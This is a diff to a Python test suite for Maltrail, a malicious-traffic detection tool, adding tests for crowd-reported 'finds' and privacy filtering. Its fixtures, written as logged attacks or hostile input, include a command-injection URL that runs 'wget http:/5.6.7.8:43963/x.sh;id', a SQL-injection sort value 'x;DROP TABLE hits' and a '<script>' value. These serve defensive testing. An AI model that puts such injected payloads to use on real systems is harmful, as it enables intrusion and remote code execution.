@@ -49,7 +49,7 @@ class Base(unittest.TestCase):
     def setUp(self):
         self.dir = tempfile.mkdtemp(prefix="maltrail-test-")
         self.addCleanup(shutil.rmtree, self.dir, True)
-        names = ("LOG_DIR", "TRAILS_FILE", "ENABLE_COMMUNITY", "COMMUNITY_URL", "UPDATE_SERVER", "STATIC_TRAILS_URL", "ALERT_CHANNELS")
+        names = ("LOG_DIR", "TRAILS_FILE", "ENABLE_COMMUNITY", "COMMUNITY_URL", "UPDATE_SERVER", "STATIC_TRAILS_URL", "ALERT_CHANNELS", "ENABLE_COMMUNITY_FINDS")
         before = dict((_, config.get(_)) for _ in names)
         self.addCleanup(lambda: config.update(before))
         config.LOG_DIR, config.TRAILS_FILE = self.dir, os.path.join(self.dir, "trails.csv")
@@ -62,7 +62,7 @@ class Base(unittest.TestCase):
                     'maltrail-test.example.org,x,(static)\nremote.example,mine,(remote custom)\nfeed.example,mine,my-feed.example\n')
         with open(os.path.join(self.dir, "%s.log" % DATE), "w") as f:
             f.write(_line("192.168.77.1", "4001", "10.0.0.53", "53", "UDP", "DNS", "evil.example", "some malware", "(static)"))
-            f.write(_line("192.168.77.2", "4002,4003", "10.0.0.53", "53", "UDP", "DNS", "(host-of-user.).evil.example", "some malware", "(static)"))
+            f.write(_line("192.168.77.2", "4002,4003", "10.0.0.53", "53", "UDP", "DNS", "(host-of-user).evil.example", "some malware", "(static)"))
             f.write(_line("9.8.7.6", "4004", "192.168.77.3", "22", "TCP", "IP", "9.8.7.6", "known attacker", "blocklist.de (+dshield.org)"))
             for trail, reference in (("own.example", "(custom)"), ("own.example", "(static)"), ("remote.example", "(remote custom)"), ("feed.example", "my-feed.example"),
                                      ("intranet.corp", "(static)"), ("intranet.corp", "(heuristic)"), (detection.NAME, "(static)")):
@@ -76,14 +76,14 @@ class ReportTest(Base):
         self.assertEqual(set(found), {"evil.example", "9.8.7.6"})
         self.assertEqual((found["evil.example"]["events"], found["evil.example"]["devices"], found["evil.example"]["inbound"]), (3, 2, False))
         self.assertEqual((found["9.8.7.6"]["events"], found["9.8.7.6"]["devices"], found["9.8.7.6"]["inbound"]), (1, 1, True))
-        self.assertEqual(set(report), {"version", "date", "setup", "trails"})
+        self.assertEqual(set(report), {"version", "date", "finds", "setup", "trails"})
         self.assertEqual(set(found["9.8.7.6"]), {"trail", "type", "list", "events", "devices", "inbound", "connected", "false_alarm"})
         self.assertEqual((found["9.8.7.6"]["list"], found["evil.example"]["list"]), ("blocklist.de", "static"))
 
     def test_nothing_of_the_network(self):
         text = json.dumps(community.report(DATE))
         self.assertIn("evil.example", text)
-        for secret in ("192.168.", "10.0.0.", "secret-sensor", "host-of-user", "intranet", "own.example", "mine", "10:11"):
+        for secret in ("192.168.", "10.0.0.", "secret-sensor", "intranet", "own.example", "mine", "10:11"):
             self.assertNotIn(secret, text)
 
     def test_setup(self):
@@ -636,7 +636,7 @@ class ServerTest(Base):
         folder = os.path.join(self.dir, "old")
         os.mkdir(folder)
         old = sqlite3.connect(os.path.join(folder, "community.sqlite"))
-        old.executescript((server.SCHEMA % (server.SUMMARY, server.SEEN, server.SEEN)).replace(", held INTEGER DEFAULT 0", "").replace(", sort INTEGER", ""))
+        old.executescript((server.SCHEMA % (server.FOUND, server.SUMMARY, server.SEEN, server.SEEN)).replace(", held INTEGER DEFAULT 0", "").replace(", sort INTEGER", ""))
         old.execute("INSERT INTO networks (hash, first, last, days, trails, unknown) VALUES ('abc', ?, ?, 3, 1, 0)", (DATE, DATE))
         old.commit()
         old.close()
@@ -714,7 +714,7 @@ class ServerTest(Base):
     def test_the_page_and_the_server_know_the_same_views(self):
         with open(os.path.join(os.path.dirname(server.__file__), "review.js")) as f:
             views = re.findall(r'(?:^\s+|views: \{ ?)"?([a-z-]+)"?: \["', f.read().split("var COLUMNS")[0], re.M)
-        self.assertEqual(set(views), set(server.Store.VIEWS) | set(server.Store.LOOKS) | set(server.Store.NETWORKS) | set(server.Store.PARTS) | {"false", "real", "journal", "findings"})
+        self.assertEqual(set(views), set(server.Store.VIEWS) | set(server.Store.LOOKS) | set(server.Store.NETWORKS) | set(server.Store.PARTS) | set(server.Store.FINDS) | {"add", "fine", "false", "real", "journal", "findings"})
 
     def test_what_happened(self):
         """The first page and the filters, with an infected device, a noisy one and somebody who knocks everywhere"""
@@ -742,6 +742,79 @@ class ServerTest(Base):
         self.page("/api/ignore", {"network": 1, "ignored": True, "note": "a test"})
         self.assertEqual(seen(), {"9.9.9.7"})
 
+    def test_what_is_not_on_the_list(self):
+        """The crowd finds new malware: from the log of one network to the page, also next to those who do not send it"""
+
+        with open(config.TRAILS_FILE, "a") as f:
+            f.write('cc,domain (suspicious),(static)\n1.2.3.4:443,metasploit (malware),(static)\nbad.example,vidar (malware),(static)\nipinfo.example,ipinfo (suspicious),(static)\n')
+        attack = "potential remote code execution attempt (suspicious)"
+        with open(os.path.join(self.dir, "%s.log" % DATE), "a") as f:
+            def write(src, dst, kind, trail, info, reference="(static)"):
+                f.write(_line(src, "4001", dst, "80", "TCP", kind, '"%s"' % trail, info, reference))
+            for trail in ("(www.new).cc", "(new).cc (HTTP 200)", "(new).cc(/login?password=hunter2)", "(*).cc"):
+                write("192.168.77.1", "10.0.0.53", "DNS", trail, "domain (suspicious)")
+            write("192.168.77.1", "10.0.0.53", "DNS", "bad.example", "vidar (malware)")
+            write("192.168.77.4", "10.0.0.53", "DNS", "(api).ipinfo.example", "ipinfo (suspicious)")
+            write("192.168.77.4", "1.2.3.4", "IPORT", "1.2.3.4:443 (connected, asked for pubsub.plex.tv)", "metasploit (malware)")
+            for attacker in ("8.8.4.1", "8.8.4.2"):
+                write(attacker, "192.168.77.3", "URL", "nas.of-user.example(/x?a=wget%20http:/5.6.7.8:43963/x.sh;id)", attack, "(heuristic)")
+            write("192.168.77.9", "192.168.77.3", "URL", "nas.of-user.example(/x?a=wget%20http:/10.0.0.7/x.sh)", attack, "(heuristic)")
+            write("192.168.77.1", "5.6.7.9", "IPORT", "5.6.7.9:8443", "potential periodic beaconing (suspicious)", "(heuristic)")
+            write("192.168.77.1", "192.168.77.8", "IPORT", "192.168.77.8:8443", "potential periodic beaconing (suspicious)", "(heuristic)")
+        report = community.report(DATE)
+        found = {(_["how"], _["what"]): _ for _ in report["finds"]}
+        self.assertEqual(set(found), {("name", "new.cc"), ("name", "new.cc/login"), ("name", "www.new.cc"), ("name", "api.ipinfo.example"), ("name", "pubsub.plex.tv"), ("name", "host-of-user.evil.example"),
+                                      ("server", "5.6.7.8:43963"), ("attack", "8.8.4.1"), ("attack", "8.8.4.2"), ("beacon", "5.6.7.9:8443")})
+        self.assertEqual((found["server", "5.6.7.8:43963"]["sources"], found["name", "new.cc"]["beside"], found["beacon", "5.6.7.9:8443"]["beside"]), (2, ["bad.example"], ["bad.example"]))
+        for secret in ("192.168.", "10.0.0.", "of-user.example", "hunter2", "own.example", "mine", "intranet"):
+            self.assertNotIn(secret, json.dumps(report))
+        config.ENABLE_COMMUNITY_FINDS = False
+        less = community.report(DATE)
+        self.assertEqual((less["finds"], less["trails"]), (None, report["trails"]))
+        config.ENABLE_COMMUNITY_FINDS = None            # not set is on
+        self.assertEqual(community.report(DATE), report)
+
+        lines = ["cc,domain (suspicious),(static)", "bad.example,vidar (malware),(static)", "ipinfo.example,ipinfo (suspicious),(static)", "evil.example,x (malware),(static)", "1.2.3.4:443,metasploit (malware),(static)"]
+        self.store.published.load(lines)
+        self.store.countries.of = lambda address: {"5.5.1.1": "HR", "5.5.2.1": "TH"}.get(address, "")
+        self.assertEqual(self.post(dict(report, id="%032x" % 1), address="5.5.1.1")[0], 200)
+        self.assertEqual(self.post(self.network(2, self.entry("cc")), address="5.5.2.1")[0], 200)       # 4.0-rc6 has none
+        self.store.refresh()
+
+        def what(view, more=""):
+            return {_["what"] for _ in self.rows(view, more)}
+        self.assertEqual(what("fresh"), {"5.6.7.8:43963", "new.cc", "new.cc/login", "www.new.cc", "5.6.7.9:8443"})      # the malware server, and what an infected device did
+        self.assertEqual(what("maybe"), {"8.8.4.1", "8.8.4.2", "pubsub.plex.tv"})                       # below a listed name there is nothing new
+        self.assertEqual((self.rows("fresh")[0]["what"], what("fresh", "&q=8443")), ("5.6.7.8:43963", {"5.6.7.9:8443"}))
+        self.assertRegex(self.rows("fresh")[0]["hosts"], r"\A1:[0-9a-f]{10}:HR\Z")                      # who it was
+        cc = [_ for _ in self.rows("every") if _["trail"] == "cc"][0]
+        self.assertEqual({_["country"]: (_["says_names"], len(_["names"])) for _ in self.rows("reporters", "&id=%d" % cc["id"])}, {"HR": (1, 3), "TH": (0, 0)})
+
+        one = {"how": "name", "what": "ok.cc", "trail": "cc", "events": 5}                              # a stranger may send anything
+        for wrong in ([], "x", 7, {"a": 1}, [None, 5, [], {}, dict(one, how="x"), dict(one, what="x.example"), dict(one, what="a b.cc"), dict(one, what="<b>.cc", trail="other"), dict(one, what=["x.cc"]),
+                                             dict(one, how="server", what="192.168.1.1:80"), dict(one, how="server", what="<script>"), dict(one, how="attack", what="nas.local"), dict(one, beside=[5, "not-sent.example"]),
+                                             {"how": "attack", "what": "8.8.4.1", "events": 1}]):
+            self.assertEqual(self.post(self.network(3, self.entry("cc"), finds=wrong), address="5.5.3.1")[0], 200)
+            if isinstance(wrong, list) and wrong:
+                self.assertEqual({tuple(_) for _ in self.store.db.execute("SELECT how, what, beside FROM finds WHERE network = 3")}, {("name", "ok.cc", ""), ("attack", "8.8.4.1", "")})
+                self.store.refresh()
+                self.assertIn("8.8.4.1", what("fresh"))     # two networks, so it is no accident
+                self.assertEqual(what("maybe"), {"8.8.4.2", "pubsub.plex.tv", "ok.cc"})
+        self.assertEqual(self.post(self.network(3, self.entry("cc"), finds=[dict(one, what="n%d.cc" % _) for _ in range(2000)]), address="5.5.3.1")[0], 200)
+        self.assertEqual(self.store.db.execute("SELECT COUNT(*) FROM finds WHERE network = 3").fetchone()[0], server.MAX_FINDS)
+
+        self.assertEqual(self.page("/api/decide", {"trail": "5.6.7.8:43963", "kind": "add", "reason": "malware server"})[0], 200)
+        self.assertEqual(self.page("/api/decide", {"trail": ["new.cc", "www.new.cc", "new.cc/login"], "kind": "fine", "reason": "a shop"})[0], 200)
+        self.store.refresh()
+        self.assertEqual((what("fresh") & {"5.6.7.8:43963", "new.cc"}, [_["trail"] for _ in self.rows("add")], len(self.rows("fine"))), (set(), ["5.6.7.8:43963"], 3))
+        self.assertNotIn("new.cc", self.ask(self.public + "/v1/false-alarms")[1])                      # those are only for us
+        self.store.published.load(lines + ["5.6.7.8:43963,x (malware),(static)"])
+        self.store.refresh()
+        self.store.trim()
+        self.assertEqual((self.rows("add"), what("fresh") & {"5.6.7.8:43963"}), ([], set()))             # published: done
+        self.post({"id": "%032x" % 1}, path="/v1/leave")
+        self.assertEqual({_[0] for _ in self.store.db.execute("SELECT DISTINCT network FROM finds")}, {3})
+
     def test_every_feed_has_its_kind(self):
         for path in glob.glob(os.path.join(ROOT, "feeds", "*.py")):
             with open(path, encoding="utf8") as f:
@@ -751,7 +824,7 @@ class ServerTest(Base):
 
     def test_the_page_asks(self):
         self.trusted(1, *([self.entry()] + [self.entry("a%d_x.example" % _, list="openphish.com", events=_, inbound=_ % 2 == 1) for _ in range(1, 121)]))
-        for view in list(server.Store.VIEWS) + list(server.Store.LOOKS) + list(server.Store.NETWORKS) + list(server.Store.PARTS) + ["false", "real", "journal"]:
+        for view in list(server.Store.VIEWS) + list(server.Store.LOOKS) + list(server.Store.NETWORKS) + list(server.Store.PARTS) + list(server.Store.FINDS) + ["add", "fine", "false", "real", "journal"]:
             for column in list(server.Store.SORTS) + list(server.Store.PART_SORTS) + ["-what", "-networks", "trails", "-first", "days", "x;DROP TABLE hits"]:
                 self.rows(view, "&sort=" + urllib.parse.quote(column))
         self.assertEqual([len(self.rows("every", "&page=%d" % _)) for _ in (0, 1, 2, 3, 10 ** 9)], [50, 50, 21, 21, 21])
